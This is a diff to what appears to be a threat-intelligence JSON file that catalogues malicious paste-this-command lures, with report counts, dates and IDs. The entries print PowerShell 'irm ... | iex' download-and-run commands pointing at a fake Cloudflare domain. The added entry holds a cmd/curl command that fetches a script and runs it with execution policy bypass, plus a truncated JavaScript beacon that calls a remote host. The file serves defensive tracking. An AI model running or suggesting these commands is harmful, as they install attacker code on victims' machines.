@@ -440,12 +440,11 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 55,
-    "ReportCount": 55,
-    "FirstSeen": "2026-12-09T12:14:30.579000+00:00",
+    "DistinctPayloadCount": 54,
+    "ReportCount": 54,
+    "FirstSeen": "2026-12-09T18:24:46.935000+00:00",
     "LastSeen": "2026-12-16T06:36:16.267000+00:00",
     "ReportIds": [
-      "cmxg3bp7q024o0omlox6k16vn",
       "cmxggjvgo05er0omleid614le",
       "cmxggp09x05n20oml285l0g8k",
       "cmxgymrn304970oml0v37x6ub",
@@ -550,7 +549,6 @@
       "irm 'cloflare-codes.beer/6871ee4db8c43f75'|iex;",
       "irm 'cloflare-codes.beer/86f67f4476559a26'|iex;",
       "irm 'cloflare-codes.beer/909a3e5e73ae1be9'|iex;",
-      "irm 'cloflare-codes.beer/b9a90f8b04dcafc7'|iex;",
       "irm 'cloflare-codes.beer/c3e590a23e13fac9'|iex;",
       "irm 'cloflare-codes.beer/c4ae5e32790eac6a'|iex;",
       "irm 'cloflare-codes.beer/ca3753ea7dd05787'|iex;",
@@ -1328,6 +1326,19 @@
     ],
     "PayloadExamples": [
       "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1"
+    ]
+  },
+  {
+    "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"<URL>\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg.page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-16T12:09:01.354000+00:00",
+    "LastSeen": "2026-12-16T12:09:01.354000+00:00",
+    "ReportIds": [
+      "cmxq37luo01550omlynvplhua"
+    ],
+    "PayloadExamples": [
+      "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat"
     ]
   },
   {
